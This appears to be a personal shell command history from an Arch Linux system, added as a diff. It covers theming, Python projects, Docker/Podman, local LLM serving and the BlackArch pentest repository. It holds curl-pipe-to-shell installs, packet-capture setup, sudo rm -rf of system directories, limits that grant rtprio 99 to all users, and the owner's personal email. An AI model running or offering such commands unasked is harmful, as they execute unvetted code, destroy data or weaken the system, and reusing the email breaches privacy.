@@ -1,0 +1,3367 @@
+clear 
+spf 
+sudo pacman -S brightnessctl playerctl
+spf 
+clear 
+yay -S dolphin 
+dolphin 
+yay -<\n>  S catppuccin-gtk-theme-mocha
+sudo pacman -S rofi-wayland
+yay -S catppuccin-gtk-theme-mocha
+agy 
+ls
+agy 
+sudo pacman -S wl-clipboard cliphist
+agy 
+clear 
+spf 
+sudo pacman -S quickshell
+sudo pacman -S ttf-nerd-fonts-symbols-mono
+sudo pacman -S ttf-jetbrains-mono-nerdsudo pacman -S ttf-jetbrains-mono-nerd
+sudo pacman -S ttf-jetbrains-mono-nerd
+fc-cache -fv<\n>    killall quickshell; quickshell &
+sudo restart now 
+sudo shutdown 
+sudo shutdown now 
+sudo reboot 
+btop 
+htop 
+spf 
+agy 
+spf 
+clear 
+cls
+nohup quickshell >/dev/null 2>&1 & disown
+powerctl
+powerprofilesctl get
+sudo pacman -S python-gobject
+aggy 
+sudo apt remove --purge kitty -y && sudo apt autoremove -y
+sudo apt remove --purge kitty -y; sudo apt autoremove -y
+sudo pacman -Rns kitty
+clear 
+sudo pacman -Rns htop
+sudo pacman -Rns vim
+cls
+sddm-greeter-qt6 --test-mode --theme ~/catppuccin-mocha-minimal
+cls
+sddm-greeter-qt6 --test-mode --theme ~/catppuccin-mocha-minimal
+cd ~/catppuccin-mocha-minimal && bash install.sh
+cd ~/catppuccin-mocha-minimal; bash install.sh
+sudo systemctl disable sddm<\n>    sudo systemctl enable lightdm
+sudo systemctl enable sddm
+cd ~/catppuccin-mocha-minimal; bash install.sh
+cls 
+cls
+cd ~/catppuccin-mocha-minimal; bash install.sh
+cls
+cd ~/catppuccin-mocha-minimal; bash install.sh
+cls
+btop 
+sudo cp /home/rhito/catppuccin-mocha-minimal/Main.qml /usr/share/sddm/themes/catppuccin-mocha-minimal/Main.qml
+yay -S qutebrowser 
+cls
+agy resume 
+qs 
+qs &&
+~/catppuccin-refind-setup/install.sh
+~/catppuccin-refind-clean/apply.sh
+sudo cp /home/rhito/catppuccin-mocha-minimal/Main.qml /usr/share/sddm/themes/catppuccin-mocha-minimal/Main.qml
+sddm-greeter --test-mode --theme /home/rhito/catppuccin-mocha-minimal
+sudo reboot 
+# Linux<\n>$ git clone https://github.com/catppuccin/qutebrowser.git ~/.config/qutebrowser/catppuccin<\n># macOS<\n>$ git clone https://github.com/catppuccin/qutebrowser.git ~/.qutebrowser/catppuccin<\n># windows<\n>$ git clone https://github.com/catppuccin/qutebrowser.git $LOCALAPPDATA/qutebrowser/config/catppuccin
+# Linux<\n>git clone https://github.com/catppuccin/qutebrowser.git ~/.config/qutebrowser/catppuccin; git clone https://github.com/catppuccin/qutebrowser.git ~/.qutebrowser/catppuccin; git clone https://github.com/catppuccin/qutebrowser.git $LOCALAPPDATA/qutebrowser/config/catppuccin
+https://github.com/catppuccin/qutebrowser
+git clone https://github.com/catppuccin/qutebrowser.git ~/.config/qutebrowser/catppuccin
+git clone https://github.com/catppuccin/qutebrowser.git ~/.qutebrowser/catppuccin<\n>
+git clone https://github.com/catppuccin/qutebrowser.git $LOCALAPPDATA/qutebrowser/config/catppuccin<\n>
+git clone https://github.com/catppuccin/qutebrowser.git $"($env.LOCALAPPDATA)/qutebrowser/config/catppuccin"
+git clone https://github.com/catppuccin/qutebrowser.git ~/.config/qutebrowser/catppuccingit clone https://github.com/catppuccin/qutebrowser.git ~/.config/qutebrowser/catppuccin
+yay -S obsidian
+killall dolphin
+agy 
+mkdir pyTest
+cd pyTest/
+zeditor 
+zed pyTest/
+whatscli/
+ls
+cd ..
+clear 
+git clone https://github.com/PalWorks/whatscli.git<\n>cd whatscli<\n>go build -o whatscli .<\n>./whatscli
+whatscli
+git clone https://github.com/NullSeile/wstui<\n>cd wstui<\n>cargo install --path .
+yay -S cago
+yay -S cargo 
+cd ..
+cls
+cd ..
+cargo install --path .
+yay -S youtube-tui
+sudo reboot 
+ay 
+rm -rf pyTest/
+yay -S uv 
+mkdir pyTest
+cd pyTest/
+uv init 
+zed . 
+uv add requests
+clear 
+agy
+uv run main.py
+clear 
+uv run main.py
+exit
+cl
+cls
+uv run main.py
+agy
+clear 
+uv run main.py
+cls
+uv run main.py
+uv run car.py
+clear
+uv run car.py
+cls 
+uv run car.py
+cls
+uv run car.py
+agy 
+cls
+uv run car.py
+cls
+uv run car.py
+curl -O https://blackarch.org/strap.sh<\n># Verify the SHA1 sum<\n><\n>echo d338a4bb95d9e09f97508da68ac9e17d963b85f6 strap.sh | sha1sum -c<\n># Set execute bit<\n><\n>chmod +x strap.sh<\n># Run strap.sh<\n><\n>sudo ./strap.sh<\n># Enable multilib following https://wiki.archlinux.org/index.php/Official_repositories#Enabling_multilib and run:<\n><\n>sudo pacman -Syu
+curl -O https://blackarch.org/strap.sh<\n>
+echo d338a4bb95d9e09f97508da68ac9e17d963b85f6 strap.sh | sha1sum -c<\n>
+echo d338a4bb95d9e09f97508da68ac9e17d963b85f6 strap.sh | sha1sum -c
+chmod +x strap.sh
+sudo ./strap.sh
+sudo pacman -Syu
+cls
+sudo pacman -Sgg | grep blackarch | cut -d' ' -f2 | sort -u<\n>
+cls
+sudo pacman -Sgg | lines | find "blackarch" | split column " " repo pkg | get pkg | uniq
+cls
+sudo pacman -Sgg <\n>  | lines <\n>  | find "blackarch" <\n>  | split column " " repo pkg <\n>  | get pkg <\n>  | uniq <\n>  | wrap "Package Name" <\n>  | to md <\n>  | save blackarch_packages.md
+zed blackarch_packages.md
+cls
+zed blackarch_packages.md
+exit
+uv run car.py
+uv run main.py
+cd src 
+clear 
+uv run main.py
+cd pytest 
+uv run main.py
+exit
+agy 
+cls
+cd src/pytest/
+uv 
+uv run main.py
+clear 
+uv run test.py
+cls
+uv run test.py
+sudo pacman -S yazi ffmpeg 7zip jq poppler fd ripgrep fzf zoxide resvg imagemagick
+cls
+def --env y [...args] {<\n>	let tmp = (mktemp -t "yazi-cwd.XXXXXX")<\n>	^yazi ...$args --cwd-file $tmp<\n>	let cwd = (open $tmp)<\n>	if $cwd != $env.PWD and ($cwd | path exists) {<\n>		cd $cwd<\n>	}<\n>	rm -fp $tmp<\n>}
+yazi
+cls
+uv run test.py
+uv add mypy 
+mypy 
+uv mypy
+cls
+btop 
+yay -S wireshark 
+cls
+yay -S wireshark-qt 
+cls
+yay -S wireshark-cli
+cls
+tshark -i wlan0
+cls
+sudo usermod -aG wireshark $USER
+cls
+sudo usermod -aG wireshark $env.USER
+sudo chgrp wireshark /usr/bin/dumpcap<\n>sudo chmod 750 /usr/bin/dumpcap<\n>sudo setcap 'CAP_NET_RAW+eip CAP_NET_ADMIN+eip' /usr/bin/dumpcap
+tshark -i wlan0
+cls
+id
+sudo usermod -aG wireshark rhito
+getent group wireshark
+tshark -D
+ip link
+tshark -i wlp2s0
+sudo tshark -i
+cls
+sudo tshark -i wlp0s20f3
+cd Downloads/O; zed . 
+uv add "fastapi[standard]"
+uv run fastapi dev 
+uv run fastapi dev --app
+uv run fastapi dev --app test.py
+cd src/pytest/
+cls
+uv run fastapi dev --app test.py
+uv run fastapi dev --app api.py
+cls
+uv run fastapi dev --app api.py
+uv run fastapi dev 
+uv add pydantic 
+cls
+uv run main.py
+uv add requests questionary rich
+uv run main.py
+cd src/pytest/
+cl
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv add --dev ruff
+# Check for lint errors<\n>uv run ruff check .<\n><\n># Automatically fix lint issues and sort imports<\n>uv run ruff check --fix .<\n><\n># Format all code (replaces Black)<\n>uv run ruff format .
+cls
+uv run main.py
+cd src/pytest/; uv run main.py
+cls
+cd ../..
+cls
+uv run test.py
+cls
+uv run test.py
+agy
+cls
+uv run test.py
+cls
+cd src/pytest/; uv run main.py
+cls
+ls
+cl
+cls
+uv run main.py
+cls
+uv add rich
+uv run main.py
+cls
+uv run main.py
+c;s
+cs
+cls
+uv run main.py
+ls
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+c;s
+cls
+cks
+cls
+uv run main.py
+cls
+uv run main.py
+uv run tester.py
+cd src/pytest/; uv run tester.py
+exit
+cls
+uv run m
+uv run main.py
+cls
+exit
+cd src/pytest/
+cls
+uv run main.py
+cls
+uv run main.py
+lcs
+cls
+uv run main.py
+agy 
+cls
+uv run main.py
+cls
+gy 
+uv run main.py
+exit
+agy
+cls
+cd src/pytest/
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cs
+cls
+printf '\U0001F352\U0001F349\U0001F34B\U0001F514\U00002B50' | wl-copy
+wl-paste
+printf '\U0001F352\U0001F349\U0001F34B\U0001F514\U00002B50' >> emojis.txt
+^wl-paste
+"\u{1F352}\u{1F349}\u{1F34B}\u{1F514}\u{2B50}" | save --append emojis.txt
+exit 
+cd src/pytest/; uv run tester.py
+cd src/pytest/; uv run main.py
+uv run main.py
+cls
+uv run main.py
+python 
+cls
+uv 
+uv python 
+cs
+cls
+uv python 
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+python -m rich.spinner
+pip install rich 
+uv run main.py
+cl
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+agy 
+cls
+agy 
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+agy 
+exit
+cd src/pytest/; uv run main.py
+cls
+uv run main.py
+aggy 
+agy 
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+exi
+exit
+uv run /home/rhito/pyTest/src/pytest/main.py
+c;s
+cls
+uv run /home/rhito/pyTest/src/pytest/main.py
+cs
+cls
+cs
+cls
+uv run /home/rhito/pyTest/src/pytest/main.py
+cls
+uv run /home/rhito/pyTest/src/pytest/main.py
+cls
+agy
+exit
+cd src/pytest/; uv run main.py
+cls
+cd src/pytest/; uv run main.py
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+uv run main.py 
+cls; uv run main.py
+cls
+cls; uv run main.py
+cls
+cls; uv run main.py
+cls
+cls; uv run main.py
+cls
+cls; uv run main.py
+cls
+cls; uv run main.py
+uv add manim 
+cls
+uv add manim 
+cls
+cls; uv run main.py
+agy 
+cls
+sudo pacman -Syu base-devel cairo pango
+clss
+cls
+uv init manimations<\n>cd manimations<\n>uv add manim
+uv run manim checkhealth
+sudo pacman -S texlive-meta
+cls
+sudo pacman -S texlive-meta
+yay -S textlive-meta
+yay -S texlive-meta
+cs
+cls
+manim -pql main.py CreateCircle
+cls
+manim -pql main.py CreateCircle
+agy 
+cls
+uv runn manim -pql main.py CreateCircle
+uv run manim -pql main.py CreateCircle
+cls
+uv run manim -pql main.py CreateCircle
+cd ..
+uv run manim -pql main.py CreateCircle
+cls
+cd src
+cd pytest 
+cls
+uv run manim -pql main.py CreateCircle
+cls
+uv run manim -pql main.py CreateCircle
+cls
+uv run manim -pql main.py CreateCircle
+cls
+uv run manim -qh main.py CreateCircle
+cd pytest 
+cd src/pytest/; uv run main.py
+cls
+uv run manim -qh main.py CreateCircle
+cls
+uv run manim -pql scene.py TextToCircle
+uv run manim -pql main.py TextToCircle
+cls
+ls
+uv run main.py 
+cls; uv run main.py
+cls
+cls; uv run main.py
+cs
+cls; uv run main.py
+cls
+cd src/pytest/; uv run main.py
+cls
+cd src/pytest/; uv run main.py
+cls
+uv run main.py 
+cls
+uv run main.py 
+cls
+uv run main.py 
+cls
+spf
+cls; uv run main.py
+cls
+cls; uv run main.py
+cls
+cls; uv run main.py
+uv add pygame 
+sudo pacman -S helix<\n>
+cls
+helix 
+cd src/pytest/; uv run main.py
+ls
+cd Downloads/
+ls
+cd .. 
+cd pytest 
+cd pyTest 
+cls
+ls
+helix . 
+exit
+cls; uv run main.py
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cd pytest 
+uv init; zed . 
+uv add requests 
+cls
+uv init; zed . 
+uv add requests 
+cls
+uv init; zed . 
+uv run main.py
+cd src/pytest/; uv run main.py
+uv add rich
+cls
+uv add rich
+cd src/pytest/; uv run main.py
+uv run main.py
+clls
+cls
+uv run main.py
+cls
+uv add PyQt5
+uv run main.py
+uv add PyQt6
+cls
+uv add PyQt6
+cls
+uv add PyQt6
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+agy 
+cls
+uv run main.py
+cls
+uv show 
+uv pip show fastapi 
+cls
+uv add fastapi 
+cls
+uv add fastapi 
+uv run main.py
+cls
+uv run main.py
+agy
+cls
+exit
+agy 
+cls
+git config --global user.email "you@example.com"<\n>  git config --global user.name "Your Name"<\n>
+git config --global user.email "rhitabrata41@gmail.com"<\n>  git config --global user.name "Rhitobroto Chakroborty"<\n>
+cs
+cls
+git 
+cls
+git config --list 
+git config --global user.email "rhitabrata41@gmail.com"<\n>  git config --global user.name "Rhitobroto Chakroborty"<\n>
+git config --list 
+cls
+git config --global user.email "rhitabrata41@gmail.com"
+cls
+git config --list
+git config --global user.email "rhitabrata41@gmail.com"
+git config --global user.name "rhitobroto"
+git config --list 
+git statis 
+git status 
+git add --all 
+git statu s
+git status
+git commit 
+cls
+agy 
+cd open-webui-5e03670f1eedf42fd2bda5df6264c41f05da0219; zed . 
+cd Downloads/
+cls
+ls
+cd open-webui-5e03670f1eedf42fd2bda5df6264c41f05da0219
+zed . 
+cls
+docker
+cls
+git init 
+git status
+git 
+git help -a 
+git init
+la
+ls -a
+cls
+sudo pacman -Syu podman podman-docker lazydocker
+# Start the root-level Podman API socket manually (non-persistent across reboots)<\n>sudo systemctl start podman.socket
+sudo systemctl status podman.socket
+# Create a dedicated socket access group<\n>sudo groupadd -f podman<\n><\n># Add your user to the group<\n>sudo usermod -aG podman $USER<\n><\n># Set group ownership on the active socket<\n>sudo chown root:podman /run/podman/podman.sock<\n>sudo chmod 0660 /run/podman/podman.sock
+cls
+# Create a dedicated socket access group<\n>sudo groupadd -f podman<\n><\n># Add your user to the group<\n>sudo usermod -aG podman $USER<\n><\n># Set group ownership on the active socket<\n>sudo chown root:podman /run/podman/podman.sock<\n>sudo chmod 0660 /run/podman/podman.sock
+# Add your user to the podman group<\n>sudo usermod -aG podman $env.USER<\n><\n># Update socket permissions<\n>sudo chown root:podman /run/podman/podman.sock<\n>sudo chmod 0660 /run/podman/podman.sock
+cls
+# Add your user to the podman group<\n>sudo usermod -aG podman $env.USER<\n><\n># Update socket permissions<\n>sudo chown root:podman /run/podman/podman.sock<\n>sudo chmod 0660 /run/podman/podman.sock
+# 1. Create the podman group<\n>sudo groupadd podman<\n><\n># 2. Add your current user to the group<\n>sudo usermod -aG podman $env.USER<\n><\n># 3. Update the socket ownership and permissions<\n>sudo chown root:podman /run/podman/podman.sock<\n>sudo chmod 0660 /run/podman/podman.sock
+podman pull docker.io/library/busybox:latest
+cls
+sudo podman pull docker.io/library/busybox:latest
+clss
+cls
+sudo modprobe overlay
+lsmod | grep overlay
+"overlay" | sudo tee /etc/modules-load.d/overlay.conf
+sudo sh -c 'echo overlay > /etc/modules-load.d/overlay.conf'
+sudo podman pull docker.io/library/busybox:latest
+lazydocker 
+cls
+lazydocker 
+cls
+lazydocker 
+sudo podman pull docker.io/library/busybox:latest
+lazydocker 
+~><\n>~> sudo podman pull docker.io/library/busybox:latest<\n>[sudo] password for rhito:<\n>Trying to pull docker.io/library/busybox:latest...<\n>Getting image source signatures<\n>Copying blob 37bb94b0940b skipped: already exists<\n>Copying config aaef90e065 done   |<\n>Writing manifest to image destination<\n>aaef90e065235eb0b2d9938be85d1b81add2902cf89affe2cdfa19be33476ac0<\n>~> lazydocker<\n>~>
+cls
+agy 
+ls
+cls
+sudo systemctl enable --now podman.socket
+export DOCKER_HOST="unix:///run/podman/podman.sock"
+cls
+sudo -E lazydocker
+$env.DOCKER_HOST = "unix:///run/podman/podman.sock"<\n>    sudo -E lazydocker
+$env.DOCKER_HOST = $"unix:///run/user/(id -u)/podman/podman.sock"
+cl
+cls
+podman 
+podman images 
+podman run docker.io/library/busybox:latest
+cls
+lazydocker 
+cls
+spf
+SPF
+spf
+cls
+nvim 
+cls
+agy 
+agu
+agu 
+agy
+cls
+agy 
+agy -c 
+ls
+agy
+brew install google-antigravity/tap/agy
+npm install -g @google/agy
+cls
+yay -S agy
+agy --version<\n>agy auth login
+cl
+cls
+pacman -Ql antigravity-cli | grep bin/
+agy install
+cls
+agy --version
+~> agy --version<\n>~>
+file /usr/bin/agy<\n>echo $status
+cls
+agy -v<\n>agy --help<\n>agy help
+sudo rm -f /var/lib/pacman/db.lck
+sudo pacman -Sc
+sudo pacman -Sy archlinux-keyring
+yay -S --rebuild --noconfirm antigravity-cli
+cls
+yay -S --rebuild --noconfirm antigravity-cli
+cls
+agy 
+cd ..
+cd .. 
+ls
+/run/media/rhito/Abhishek/arch/podman
+sudo pacman -S fuse-overlayfs
+cs
+cls
+mkdir -p /run/media/rhito/Abhishek/arch/podman/open-webui/data<\n>
+cls
+lazydocker 
+podman 
+podman ps
+lazydocker 
+cls
+sudo /home/rhito/nuke-podman.sh<\n>
+sudo systemctl stop podman.socket podman.service 2>/dev/null<\n>sudo systemctl disable podman.socket podman.service 2>/dev/null<\n>sudo pacman -Rns --noconfirm podman podman-docker crun conmon netavark aardvark-dns catatonit containers-common passt fuse-overlayfs criu libnet<\n>sudo rm -rf /etc/containers /var/lib/containers /run/podman /run/containers<\n>
+cks
+cls
+which podman 2>/dev/null || echo "podman: NOT FOUND"<\n>which docker 2>/dev/null || echo "docker: NOT FOUND"<\n>pacman -Qs "podman|containers-common|crun|netavark" || echo "All container packages removed"<\n>ls -ld /etc/containers /var/lib/containers 2>/dev/null || echo "System container directories gone"
+rm -f /home/rhito/nuke-podman.sh
+cls
+which podman docker<\n>
+pacman -Qs podman<\n>
+cd Downloads/
+sudo pacman -Syu<\n>sudo pacman -S git base-devel cmake
+git clone https://github.com/ggml-org/llama.cpp<\n>Set-Location -Path .\llama.cpp
+cls
+cd llama.cpp
+cmake -B build -DGGML_NATIVE=ON
+cls
+lscpu
+sudo cpupower frequency-set -g performance
+sudo -S cpupower 
+sudo pacman -S cpupower 
+sudo cpupower frequency-set -g performance
+nice -n -20 .\build\bin\llama-cli -m model.gguf -p "Your prompt" -t <YOUR_PHYSICAL_CORE_COUNT> --mlock -b 512
+cls
+nice -n -20 .\build\bin\llama-cli -m model.gguf -p "Your prompt" -t <YOUR_PHYSICAL_CORE_COUNT> --mlock -b 512
+cls
+sudo nice -n -20 ./build/bin/llama-cli -m model.gguf -p "Your prompt" -t <YOUR_PHYSICAL_CORE_COUNT> --mlock -b 512
+clear 
+agy  
+yay -Rn agy 
+yay -Rn antigravity-cli
+cmake -B build -DGGML_NATIVE=ON<\n>cmake --build build --config Release -j $env:NUMBER_OF_PROCESSORS
+yay -S --rebuild --noconfirm antigravity-cli
+agy
+clear 
+cmake -B build -DGGML_NATIVE=ON
+yay -S antigravity
+cmake --build build --config Release -j (nproc)
+cs
+cls
+sudo nice -n -20 ./build/bin/llama-bench -m test-model.gguf -t <YOUR_PHYSICAL_CORE_COUNT> -p 512 -n 128
+cls
+sudo nice -n -20 ./build/bin/llama-bench -m test-model.gguf -t <YOUR_PHYSICAL_CORE_COUNT> -p 512 -n 128
+cls
+sudo reboot
+cd llama.cpp
+ls
+ls Downloads/
+cd Downloads/llama.cpp/
+ls
+cls
+run-llama ~/qwen-1.5b.gguf -cnv
+cls
+sudo sed -i 's/--mlock/-lm mlock/g; /--no-mmap/d' /usr/local/bin/run-llama
+run-llama ~/qwen-1.5b.gguf -cnv
+cls
+sudo sed -i 's/-fa/-fa on/g; /--cont-batching/d' /usr/local/bin/run-llama
+run-llama ~/qwen-1.5b.gguf -cnv
+cls
+run-llama ~/qwen-1.5b.gguf
+cl
+cls
+sudo sed -i 's/cache-type-k q8_0/cache-type-k q4_0/g; s/cache-type-v q8_0/cache-type-v q4_0/g' /usr/local/bin/run-llama
+run-llama ~/qwen-1.5b.gguf
+cl
+cls
+mkdir -p /home/rhito/Downloads/models && \<\n>curl -L --progress-bar -o /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf \<\n>  "https://huggingface.co/Qwen/Qwen2.5-Coder-7B-Instruct-GGUF/resolve/main/qwen2.5-coder-7b-instruct-q4_k_m.gguf"
+mkdir -p /home/rhito/Downloads/models; curl -L --progress-bar -o /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf \<\n>  "https://huggingface.co/Qwen/Qwen2.5-Coder-7B-Instruct-GGUF/resolve/main/qwen2.5-coder-7b-instruct-q4_k_m.gguf"
+cls
+curl -L --progress-bar -o /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf "https://huggingface.co/Qwen/Qwen2.5-Coder-7B-Instruct-GGUF/resolve/main/qwen2.5-coder-7b-instruct-q4_k_m.gguf"
+run-llama --server /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf --ctx-size 16384
+cls
+run-llama /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf
+cls
+/home/rhito/Downloads/llama.cpp/build/bin/llama-cli -m /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf -ngl 20 -t 6 -tb 8 -fa on --cache-type-k q4_0 --cache-type-v q4_0
+sudo sed -i '/-lm mlock/d' /usr/local/bin/run-llama<\n>sudo sed -i '/--ctx-size 4096/d' /usr/local/bin/run-llama
+grep "mlock" /usr/local/bin/run-llama
+run-llama /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf
+run-llama --server /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf --ctx-size 16384
+cl
+cls
+run-llama --server /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf --ctx-size 16384 --reasoning off
+run-llama /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf --ctx-size 16384 --reasoning off
+cl
+cls
+run-llama /home/rhito/Downloads/models/qwen2.5-coder-7b-instruct-q4_k_m.gguf --ctx-size 16384 --reasoning off
+curl -fsSL https://pi.dev/install.sh | sh
+curl -fsSL https://bun.sh/install | bash
+curl -L --progress-bar -o /home/rhito/Downloads/models/deepseek-coder-v2-lite-q4_k_m.gguf "https://huggingface.co/bartowski/DeepSeek-Coder-V2-Lite-Instruct-GGUF/resolve/main/DeepSeek-Coder-V2-Lite-Instruct-Q4_K_M.gguf"
+curl -fsSL https://pi.dev/install.sh | sh
+cls
+docke 
+docker 
+clear 
+cls
+run-llama --server /home/rhito/Downloads/models/deepseek-coder-v2-lite-q4_k_m.gguf --ctx-size 16384
+cs
+ccls
+cls
+cd /home/rhito/lobechat; docker compose up -d
+cls
+sudo cd /home/rhito/lobechat; docker compose up -d
+sudo docker compose up -d 
+cls
+lazydocker 
+cs
+cls
+docker ps 
+sudo docker ps 
+sudo usermod -aG docker $USER
+sudo usermod -aG docker $env.USER
+lazydocker
+cls
+cd /home/rhito/lobechat && sudo docker compose up -d
+cd /home/rhito/lobechat; sudo docker compose up -d
+cls
+sudo docker ps
+sudo docker logs lobechat --tail 30
+cls
+cd /home/rhito/lobechat && sudo docker compose up -d --force-recreate
+cd /home/rhito/lobechat; sudo docker compose up -d --force-recreate
+cd /home/rhito/lobechat && sudo docker compose up -d --force-recreate
+cd /home/rhito/lobechat; sudo docker compose up -d --force-recreate
+clear 
+cd /home/rhito/lobechat && sudo docker compose up -d --force-recreate
+cd /home/rhito/lobechat; sudo docker compose up -d --force-recreate
+run-llama --server /home/rhito/Downloads/models/deepseek-coder-v2-lite-q4_k_m.gguf --ctx-size 16384
+sudo docker stop lobechat 2>/dev/null; \<\n>sudo docker rm -f -v lobechat 2>/dev/null; \<\n>sudo docker rmi -f lobehub/lobe-chat:latest 2>/dev/null; \<\n>sudo docker volume prune -f
+cls
+cl
+cls
+cl
+clear 
+do -i { sudo docker stop lobechat } | ignore; do -i { sudo docker rm -f -v lobechat } | ignore; do -i { sudo docker rmi -f lobehub/lobe-chat:latest } | ignore; sudo docker volume prune -f
+sudo docker ps -a | grep -i lobe; sudo docker images | grep -i lobe
+clear 
+cd /home/rhito/open-webui; sudo docker compose up -d
+cls
+lazydocker
+sudo lazydocker 
+cls
+sudo docker logs open-webui --tail 30
+cls
+cd /home/rhito/open-webui; sudo docker compose up -d --force-recreate
+cls
+sudo lazydocker 
+cd /home/rhito/open-webui; sudo docker compose up -d --force-recreate
+cls
+sudo lazydocker 
+cls
+sudo docker logs open-webui --tail 30
+sudo docker logs open-webui --tail 100
+cls
+cd /home/rhito/open-webui; sudo docker compose down; sudo docker compose up -d
+sudo docker logs open-webui --tail 25
+cls
+cd /home/rhito/open-webui; sudo docker compose down; sudo docker compose up -d
+sudo lazydocker 
+cls
+cd /home/rhito/open-webui; sudo docker compose up -d
+cls
+ip 
+ip -a
+ip addr
+yay -S librewolf 
+yay -Rn librrewolf
+yay -S librewolf 
+yay -Rn librewolf
+cls
+pi 
+ls
+cd .. 
+ls
+cd .. 
+ls
+cls
+ls
+cd ~/.config
+ls
+pi config 
+zed ~/.pi/agent/settings.json
+zed ~/.pi/
+run-llama --server /home/rhito/Downloads/models/deepseek-coder-v2-lite-q4_k_m.gguf --ctx-size 16384
+pi
+cls
+pi
+cls
+pi
+cls
+export LLAMA_BASE_URL=http://127.0.0.1:8080<\n>export LLAMA_API_KEY=optional-secret<\n>pi
+cls
+pi 
+cls
+pi 
+cl
+cls
+pi 
+cls
+curl http://127.0.0.1:8080/health<\n>curl http://127.0.0.1:8080/models
+cls
+pi 
+cls
+$env.LLAMA_BASE_URL = "http://127.0.0.1:8080"<\n>$env.LLAMA_API_KEY = "optional-secret"
+pi
+cls
+http get "http://127.0.0.1:8080/v1/models"
+run-llama --server /home/rhito/Downloads/models/deepseek-coder-v2-lite-q4_k_m.gguf --ctx-size 16384 --alias deepseek-coder 
+cls
+pi
+cls
+pi
+cls
+$env.LOCAL_LLM_BASE_URL = "http://127.0.0.1:8080/v1"
+pi
+$env.OPENAI_BASE_URL = "http://127.0.0.1:8080/v1"<\n>$env.OPENAI_API_KEY = "llama"
+pi
+cls
+pi
+yay -Rn pi 
+npm uninstall -g @earendil-works/pi-coding-agent
+rm -rf ~/.pi
+node --version<\n>npm --version
+$env.PATH = ($env.PATH | split row (char esep) | append '/home/rhito/.npm-global/bin')
+config nu --env
+config nu -
+config nu -h
+config nu
+vim 
+nvim 
+cls
+helix /home/rhito/.config/nushell/config.nu
+npm
+npm 
+pi --list-models 
+pii 
+cls
+pi 
+cls
+pi install npm:pi-mcp-adapter
+pi install npm:pi-web-access
+pi install npm:@juicesharp/rpiv-ask-user-question
+pi install npm:@juicesharp/rpiv-todo
+pi install npm:pi-goal-x
+cls
+pi 
+pi install npm:pi-background-tasks
+pi install npm:pi-lens
+pi install npm:context-mode
+pi install npm:@dietrichgebert/ponytail
+pi install npm:pi-simplify
+spf 
+cls
+sudo pacman -S ntfs-3g
+cls
+sudo ntfsfix /dev/sda1
+sudo pacman -S ntfs-3g
+sudo ntfsfix /dev/sda1
+sudo pacman -S ntfs-3g
+sudo ntfsfix /dev/sda1
+cls
+sudo pacman -S ntfsprogs
+sudo ntfsfix /dev/sda1
+sudo mkdir -p /mnt/Abhishek<\n>sudo mount -t ntfs-3g /dev/sda1 /mnt/Abhishek
+sudo bash -c 'mkdir -p /etc/udisks2 && echo -e "[defaults]\nntfs_drivers=ntfs-3g,ntfs" > /etc/udisks2/mount_options.conf'
+sudo umount /mnt/Abhishek
+cls
+# 1. Force Intel Energy Performance Bias to 0 (Maximum Performance) across all cores<\n>bash -c 'for epb in /sys/devices/system/cpu/cpu*/power/energy_perf_bias; do echo 0 > "$epb"; done'<\n><\n># 2. Raise Intel RAPL Power Limits to 35W sustained / 64W burst<\n>bash -c 'echo 35000000 > /sys/class/powercap/intel-rapl/intel-rapl:0/constraint_0_power_limit_uw; echo 64000000 > /sys/class/powercap/intel-rapl/intel-rapl:0/constraint_1_power_limit_uw'<\n><\n># 3. Grant real-time scheduling priority (rtprio 99, nice -20) permanently<\n>"<\n>* soft rtprio 99<\n>* hard rtprio 99<\n>* soft nice -20<\n>* hard nice -20<\n>root soft rtprio 99<\n>root hard rtprio 99<\n>root soft nice -20<\n>root hard nice -20<\n>" | sudo tee -a /etc/security/limits.d/99-max-performance.conf<\n><\n># 4. Re-run master unleash script to lock in the new power ceilings<\n>sudo /usr/local/bin/unleash.sh
+cd /home/rhito/open-webui; sudo docker compose restart
+ls
+docker ps 
+ping google.com
+id -u 
+docker compose up -d 
+cd selfhost/jellyfin/
+docker compose up -d 
+cls
+docker logs qbittorrent 
+sudo docker compose down 
+cd /run/media/rhito/Abhishek/arch/selfhost/jellyfin 
+sudo docker compose down 
+cls
+docker compose up -d 
+docker logs qbittorrent 
+docker compose down
+docker compose up -d 
+cls
+lazydocker
+cd /run/media/rhito/Abhishek/arch/selfhost/jellyfin 
+ls
+cd /run/media/rhito/Abhishek/arch/selfhost/jellyfin 
+docker compose up -d 
+docker compose down 
+docker compose up -d 
+cd /run/media/rhito/Abhishek/arch/selfhost/jellyfin 
+docker compose down
+cs
+cls
+docker ps 
+ls
+docker compose down
+systemctl stop docker 
+cls
+adb 
+sudo shutdown now 
+lsblk 
+df -h 
+ncdu / --exclude /media --/run/timeshift
+yay -Scc 
+cls
+flatpak 
+cls
+ncdu / --exclude /media --exclude /run/timeshift
+yay -Scc
+cl
+cls
+sudo rm -rf /var/cache/pacman/pkg/download-*
